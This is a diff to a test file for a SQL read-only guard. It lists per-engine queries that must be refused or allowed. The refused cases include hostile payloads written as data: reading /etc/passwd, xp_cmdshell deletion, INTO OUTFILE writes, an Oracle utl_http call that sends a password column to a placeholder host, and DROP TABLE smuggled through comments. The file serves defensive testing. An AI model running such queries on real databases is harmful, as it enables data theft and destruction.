@@ -1,7 +1,7 @@
 import { describe, it, expect } from "vitest";
 import type { SqlConnectorType } from "../../connectors/interface.js";
 import { readOnlyRules } from "../read-only-rules.js";
-import { policyFromReadonly, sqlVerdict } from "../sql-access-policy.js";
+import { isSqlAllowed } from "../sql-access-policy.js";
 
 /**
  * Every way around read-only mode we know of, against every engine. The types
@@ -30,6 +30,15 @@ const parenthesizedWrites = [
   "(SELECT 1); DROP TABLE t",
   "(WITH c AS (SELECT 1) DELETE FROM t)",
   "((INSERT INTO t VALUES (1)))",
+];
+
+const mysqlParenthesizedWrites = [
+  ...parenthesizedWrites,
+  "(SELECT 1) DELETE FROM t",
+  "(SELECT 1 INTO @a)",
+  "(SELECT 1) INTO OUTFILE '/tmp/x'",
+  "(SELECT 1) UNION (SELECT 2) INTO OUTFILE '/tmp/x'",
+  "(SELECT 1) UNION (SELECT LOAD_FILE('/etc/passwd'))",
 ];
 
 const attacks: Record<string, Row> = {
@@ -77,32 +86,33 @@ const attacks: Record<string, Row> = {
   },
   "hides a write behind a leading parenthesis": {
     ...every(...parenthesizedWrites),
-    mysql: [
-      ...parenthesizedWrites,
-      "(SELECT 1) DELETE FROM t",
-      "(SELECT 1 INTO @a)",
-      "(SELECT 1) INTO OUTFILE '/tmp/x'",
-      "(SELECT 1) UNION (SELECT 2) INTO OUTFILE '/tmp/x'",
-      "(SELECT 1) UNION (SELECT LOAD_FILE('/etc/passwd'))",
-      "EXPLAIN ANALYZE (DELETE FROM t)",
-    ],
-    mariadb: [
-      ...parenthesizedWrites,
-      "(SELECT 1) DELETE FROM t",
-      "(SELECT 1 INTO @a)",
-      "(SELECT 1) INTO OUTFILE '/tmp/x'",
-      "(SELECT 1) UNION (SELECT 2) INTO OUTFILE '/tmp/x'",
-      "(SELECT 1) UNION (SELECT LOAD_FILE('/etc/passwd'))",
-      "ANALYZE (DELETE FROM t)",
-    ],
+    mysql: [...mysqlParenthesizedWrites, "EXPLAIN ANALYZE (DELETE FROM t)"],
+    mariadb: [...mysqlParenthesizedWrites, "ANALYZE (DELETE FROM t)"],
+    sqlite: [...parenthesizedWrites, "(PRAGMA journal_mode = WAL)"],
     sqlserver: [
       "(DELETE FROM t)",
       "(SELECT 1 AS n) DELETE FROM t",
       "(SELECT 1 AS n) UNION (SELECT 2)DROP TABLE t",
       "(SELECT * INTO t2 FROM t)",
     ],
-    oracle: ["(DELETE FROM t)", "(SELECT 1 FROM dual); DROP TABLE t", "(SELECT 1 FROM dual)\n/\nDROP TABLE t"],
-    clickhouse: ["(DELETE FROM t)", "(SELECT 1); DROP TABLE t", "(SELECT 1) INTO OUTFILE 'x.csv'"],
+    oracle: [
+      "(DELETE FROM t)",
+      "(SELECT 1 FROM dual); DROP TABLE t",
+      "(SELECT 1 FROM dual)\n/\nDROP TABLE t",
+      "(EXPLAIN PLAN FOR DELETE FROM t)",
+      "(WITH c AS (DELETE FROM t) SELECT 1 FROM dual)",
+      "(SELECT UTL_HTTP.REQUEST('http://x') FROM dual)",
+      "()",
+    ],
+    clickhouse: [
+      "(DELETE FROM t)",
+      "(INSERT INTO t VALUES (1))",
+      "(SELECT 1); DROP TABLE t",
+      "(SELECT 1) INTO OUTFILE 'x.csv'",
+      "(SELECT * FROM url('http://x', CSV))",
+      "(SHOW TABLES)",
+      "( ( ",
+    ],
   },
   "declares a routine inside a query": {
     postgres: none("a query declares no routine"),
@@ -117,6 +127,7 @@ const attacks: Record<string, Row> = {
       "WITH PROCEDURE p IS BEGIN NULL; END; FUNCTION f RETURN NUMBER IS BEGIN p; RETURN 1; END; SELECT f FROM dual",
       'WITH FUNCTION "f" RETURN NUMBER IS BEGIN EXECUTE IMMEDIATE \'DROP TABLE t\'; RETURN 1; END; SELECT "f" FROM dual',
       "SELECT /*+ WITH_PLSQL */ * FROM (WITH FUNCTION f RETURN NUMBER IS BEGIN RETURN 1; END; SELECT f FROM dual)",
+      'WITH /* x */ FUNCTION "f" RETURN NUMBER IS BEGIN RETURN 1; END; SELECT "f" FROM dual',
       "WITH FUNCTION as$fn RETURN NUMBER IS BEGIN RETURN 1; END; SELECT as$fn FROM dual",
       "WITH FUNCTION f RETURN NUMBER IS BEGIN CASE WHEN 1=1 THEN RETURN 1; ELSE RETURN 0; END CASE; END; SELECT f FROM dual",
     ],
@@ -180,6 +191,8 @@ const attacks: Record<string, Row> = {
     oracle: ["SELECT DBMS_XSLPROCESSOR.READ2CLOB('D', 'x') FROM dual"],
     clickhouse: [
       "SELECT file('x')",
+      "SELECT * FROM file('/etc/passwd', 'LineAsString')",
+      "SELECT * FROM executable('script.sh', 'TSV', 'x String')",
       "SELECT * FROM icebergLocal('/x')",
       "SELECT * FROM executablePool('x', TabSeparated, 'a String')",
     ],
@@ -194,12 +207,18 @@ const attacks: Record<string, Row> = {
     mysql: none("no such function"),
     mariadb: none("no such function"),
     sqlite: none("embedded, no such function"),
-    sqlserver: ["SELECT * FROM OPENQUERY(s, 'DROP TABLE t')", "SELECT * FROM OPENDATASOURCE('p', 'x').d.dbo.t"],
+    sqlserver: [
+      "SELECT * FROM OPENQUERY(s, 'DROP TABLE t')",
+      "WITH cte AS (SELECT * FROM OPENQUERY(srv, 'DROP TABLE t')) SELECT * FROM cte",
+      "SELECT * FROM OPENDATASOURCE('p', 'x').d.dbo.t",
+    ],
     oracle: [
       "SELECT utl_http.request('http://x') FROM dual",
       "SELECT utl_http.request@lb('http://x') FROM dual",
       `SELECT "SYS"."UTL_HTTP"."REQUEST" @ "LB.WORLD" ('http://x') FROM dual`,
       "SELECT httpuritype@lb('http://x') FROM dual",
+      "SELECT utl_http.request('http://x/' || (SELECT password FROM t)) FROM dual",
+      "SELECT utl_inaddr.get_host_address('x') FROM dual",
       "SELECT utl_inaddr.get_host_name FROM dual",
       "SELECT SYS.UTL_INADDR.GET_HOST_ADDRESS@lb FROM dual",
       `SELECT "UTL_INADDR"."GET_HOST_NAME" FROM dual`,
@@ -210,6 +229,11 @@ const attacks: Record<string, Row> = {
     ],
     clickhouse: [
       "SELECT * FROM url('http://x')",
+      "SELECT * FROM URL ('http://x', CSV)",
+      "SELECT * FROM s3('https://bucket.s3.amazonaws.com/x.csv')",
+      "SELECT * FROM remote('other:9000', db.t)",
+      "SELECT * FROM mysql('h:3306', 'db', 't', 'u', 'p')",
+      "SELECT count() FROM (SELECT * FROM postgresql('h:5432', 'db', 't', 'u', 'p'))",
       "SELECT * FROM icebergS3('http://x')",
       "SELECT * FROM deltaLakeAzureCluster('c', 'x')",
       "SELECT * FROM remoteSecure('h', d.t)",
@@ -234,6 +258,8 @@ const attacks: Record<string, Row> = {
   "hides SQL in an executable comment": {
     postgres: none("comments are never run"),
     mysql: [
+      "/*!50000 DELETE FROM users WHERE 1=1 */",
+      "/*!50000 SELECT 1 */",
       "SELECT /*!50000 load_file*/('x')",
       "SELECT /*!load_file*/('x')",
       "SELECT /*!50000 get_lock*/('x', 1)",
@@ -250,6 +276,7 @@ const attacks: Record<string, Row> = {
       "SELECT 1 /*!999999 sql_cache /* */; DROP TABLE t -- */",
     ],
     mariadb: [
+      "/*M! DELETE FROM users */",
       "SELECT /*M!100000 load_file*/('x')",
       "SELECT /*!50000 get_lock*/('x', 1)",
       "SELECT 1 /*M! ' */; COMMIT; SET SESSION TRANSACTION READ WRITE; DROP TABLE t -- '",
@@ -266,6 +293,11 @@ const attacks: Record<string, Row> = {
     mariadb: ["PREPARE s FROM 'DROP TABLE t'", "EXECUTE IMMEDIATE 'DROP TABLE t'"],
     sqlite: none("no dynamic SQL"),
     sqlserver: [
+      "EXECUTE('DELETE FROM users')",
+      "WITH cte AS (SELECT 1) EXEC('DELETE FROM users')",
+      "WITH cte AS (SELECT 1) EXECUTE('DELETE FROM users')",
+      "WITH cte AS (SELECT 1) sp_executesql N'DELETE FROM users'",
+      "WITH cte AS (SELECT 1) xp_cmdshell 'del *.*'",
       "EXEC('DROP TABLE t')",
       "sp_executesql N'DROP TABLE t'",
       "SELECT 1 a EXEC('DROP TABLE t')",
@@ -273,6 +305,7 @@ const attacks: Record<string, Row> = {
     ],
     oracle: [
       "BEGIN EXECUTE IMMEDIATE 'DROP TABLE t'; END;",
+      "SELECT dbms_scheduler . create_job('x') FROM dual",
       "SELECT dbms_sql.open_cursor FROM dual",
       "SELECT DBMS_XMLGEN.GETXML('SELECT utl_http.request(''http://x'') FROM dual') FROM dual",
     ],
@@ -371,6 +404,15 @@ const reads: Record<SqlConnectorType, readonly string[]> = {
     "SELECT pg_size_pretty(pg_database_size('d'))",
   ],
   mysql: [
+    "SHOW TABLES",
+    "DESCRIBE users",
+    "SHOW CREATE TABLE users",
+    "/* comment */ SELECT 1",
+    "WITH `replace` AS (SELECT 1) SELECT * FROM `replace`",
+    "WITH c AS (SELECT REPLACE(name, 'a', 'b') FROM users) SELECT * FROM c",
+    "SELECT load_file FROM documents",
+    "SELECT count(*) AS get_lock FROM t",
+    "SELECT pg_read_file FROM t",
     "SELECT `load_file`, `get_lock` FROM `t`",
     "SELECT * FROM `load_file` WHERE a IN ('get_lock(1)')",
     "SELECT col1, into_date FROM t",
@@ -386,11 +428,14 @@ const reads: Record<SqlConnectorType, readonly string[]> = {
     "EXPLAIN DELETE FROM t",
   ],
   mariadb: [
+    "SHOW CREATE PROCEDURE my_proc",
     "SELECT `load_file` FROM `t`", "SELECT 1.0 AS n FROM t",
     "ANALYZE SELECT 1", "ANALYZE (SELECT 1)", "ANALYZE FORMAT=JSON SELECT 1", "EXPLAIN UPDATE t SET a = 1",
   ],
-  sqlite: ['SELECT "load_extension" FROM t', "SELECT [load_extension] FROM t", "PRAGMA table_info(t)"],
+  sqlite: ["(SELECT 1)", 'SELECT "load_extension" FROM t', "SELECT [load_extension] FROM t", "PRAGMA table_info(t)"],
   sqlserver: [
+    "SELECT openquery FROM logs",
+    "SELECT openquery_audit FROM logs",
     "SELECT [use], [set], [delete], [open] FROM t",
     'SELECT "use" AS "close" FROM t',
     "SELECT 'DELETE FROM t' AS s -- USE master",
@@ -412,6 +457,9 @@ const reads: Record<SqlConnectorType, readonly string[]> = {
   ],
   oracle: [
     'SELECT "UTL_HTTP" FROM t',
+    "SELECT utl_http FROM audit_log",
+    "SELECT * FROM dbms_sql",
+    "SELECT dbms_sql.foo FROM t dbms_sql",
     "SELECT utl_http.a FROM t utl_http",
     "SELECT utl_inaddr.host_name, get_host_name FROM t utl_inaddr",
     "SELECT s.CURRVAL FROM dual",
@@ -419,22 +467,26 @@ const reads: Record<SqlConnectorType, readonly string[]> = {
     "SELECT 10 / 2 FROM dual",
     "SELECT DBMS_METADATA.GET_DDL('TABLE', 'T') FROM dual",
     "(SELECT 1 FROM dual) UNION (SELECT 2 FROM dual)",
-    "SELECT 'with function' AS s, with_function FROM t",
+    "( ( SELECT 1 FROM dual ) ) ORDER BY 1",
+    "(WITH c AS (SELECT 1 a FROM dual) SELECT a FROM c) UNION ALL (SELECT 2 FROM dual)",
+    "SELECT 'with function' AS s, function FROM t",
+    "SELECT * FROM t$with function#1",
+    "WITH procedure$1 AS (SELECT 1 n FROM dual) SELECT n FROM procedure$1",
     "WITH function名 AS (SELECT 1 n FROM dual) SELECT n FROM function名; SELECT 2 FROM dual",
   ],
   clickhouse: [
     'SELECT "file", `url` FROM t',
+    "SELECT * FROM clusterAllReplicas('default', system.query_log)",
+    "SELECT url, file, domain(url) AS remote FROM hits",
     "SELECT URLHash(u), icebergBucket(4, a), domain(url) FROM t",
     "SELECT * FROM remote_hosts",
     "SELECT dictGet('d', 'a', 1), * FROM numbers(5)",
     "SELECT 'a\\\\' AS p, (1) AS n",
     "(SELECT 1) UNION ALL (SELECT 2)",
+    "/* both */ ( (SELECT 1) UNION ALL (SELECT 2) ) LIMIT 1",
   ],
   duckdb: ["SELECT read_csv FROM t", "FROM t", 'SELECT "query" FROM t', "SUMMARIZE t", "(SELECT 1) UNION ALL (SELECT 2)"],
 };
-
-const verdict = (dialect: SqlConnectorType, sql: string) =>
-  sqlVerdict(policyFromReadonly(true), sql, dialect);
 
 describe("read-only mode refuses what", () => {
   describe.each(Object.entries(attacks))("%s", (_attack, row) => {
@@ -442,7 +494,7 @@ describe("read-only mode refuses what", () => {
       "notApplicable" in cell ? [] : cell.map((sql) => [dialect as SqlConnectorType, sql] as const)
     );
     it.each(cases)("%s: %s", (dialect, sql) => {
-      expect(verdict(dialect, sql)).toBe("deny");
+      expect(isSqlAllowed(sql, dialect, true)).toBe(false);
     });
   });
 
@@ -454,7 +506,7 @@ describe("read-only mode refuses what", () => {
       ...rules.functions.flatMap((name) => [`${name}('x')`, `${name.toUpperCase()} ('x')`]),
       ...rules.packages.flatMap((name) => [`${name}.f('x')`, `"${name.toUpperCase()}"."F"('x')`]),
     ];
-    const allowed = calls.filter((call) => verdict(dialect, `SELECT * FROM t WHERE a = ${call}`) !== "deny");
+    const allowed = calls.filter((call) => isSqlAllowed(`SELECT * FROM t WHERE a = ${call}`, dialect, true));
     expect(allowed).toEqual([]);
   });
 });
@@ -464,18 +516,20 @@ describe("read-only mode allows", () => {
     sqls.map((sql) => [dialect as SqlConnectorType, sql] as const)
   );
   it.each(cases)("%s: %s", (dialect, sql) => {
-    expect(verdict(dialect, sql)).toBe("allow");
+    expect(isSqlAllowed(sql, dialect, true)).toBe(true);
   });
 });
 
-
 describe.each(["mysql", "mariadb"] as const)("%s read-only query forms", (dialect) => {
   it.each([
+    "ANALYZE", "WITH replace AS (SELECT 1) SELECT * FROM replace",
+    "WITH c AS (SELECT 1) REPLACE INTO users VALUES (1, 'test')",
+    "SELECT * FROM (SELECT LOAD_FILE('/etc/passwd') AS x) t",
     "ANALYZE TABLE t", "TABLE t", "VALUES ROW(1)", "(TABLE t)", "(VALUES ROW(1))",
     "(SELECT 1) UNION (TABLE t)", "SELECT 1; SELECT (", "SELECT 1; SET @v = 1",
     "SELECT 1 UNION SELECT GET_LOCK('x', 1)", "SELECT db.`load_file`('x')",
   ])("denies %s", (sql) => {
-    expect(verdict(dialect, sql)).toBe("deny");
+    expect(isSqlAllowed(sql, dialect, true)).toBe(false);
   });
 
   it.each([
@@ -485,6 +539,6 @@ describe.each(["mysql", "mariadb"] as const)("%s read-only query forms", (dialec
     "(WITH c AS (SELECT 1) SELECT * FROM c)", "WITH c AS (SELECT 1) (SELECT * FROM c)", "EXPLAIN (SELECT 1)",
     "(SELECT 1); (SELECT 2)",
   ])("allows %s", (sql) => {
-    expect(verdict(dialect, sql)).toBe("allow");
+    expect(isSqlAllowed(sql, dialect, true)).toBe(true);
   });
 });
